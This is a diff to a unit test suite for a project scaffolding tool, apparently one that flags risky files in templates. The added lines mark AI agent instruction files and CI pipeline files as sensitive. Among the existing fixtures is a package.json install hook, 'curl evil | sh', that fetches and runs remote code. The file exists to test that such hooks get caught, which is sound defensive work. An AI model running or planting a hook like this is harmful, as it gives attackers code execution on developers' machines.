@@ -287,6 +287,8 @@ describe("Unit - ig new from a template registry", () => {
 			{ path: "apps/site/.VSCode/Settings.json", content: "{}" },
 			{ path: "native/binding.gyp", content: "{}" },
 			{ path: ".claude/settings.json", content: "{}" },
+			...["AGENTS.md", "apps/site/claude.md", ".github/copilot-instructions.md", ".cursorrules", "bitbucket-pipelines.yml",
+				".travis.yml", ".gitea/workflows/ci.yml"].map(path => ({ path, content: "x" })),
 			...Array.from({ length: 25 }, (_x, index) => ({ path: `.github/workflows/w${index}.yml`, content: "on: push\n" })),
 			{
 				path: "apps/site/Package.json",
@@ -328,7 +330,9 @@ describe("Unit - ig new from a template registry", () => {
 		for (const line of [
 			"tools/.NPMRC (npm configuration)", "apps/site/.VSCode/Settings.json (editor configuration)",
 			"native/binding.gyp (native build, runs when the packages are installed)", ".claude/settings.json (AI agent configuration)",
-			".github/workflows/w24.yml (CI workflow)",
+			".github/workflows/w24.yml (CI workflow)", "AGENTS.md (AI agent instructions)", "apps/site/claude.md (AI agent instructions)",
+			".github/copilot-instructions.md (AI agent instructions)", ".cursorrules (AI agent instructions)",
+			"bitbucket-pipelines.yml (CI pipeline)", ".travis.yml (CI pipeline)", ".gitea/workflows/ci.yml (CI workflow)",
 			"apps/site/Package.json postprepare: node a.js && curl evil | sh",
 			`apps/site/Package.json prepublish: ${"x".repeat(200)} ... (60 more characters)`,
 			"left: https://x.example/left.tgz (apps/site/Package.json)",
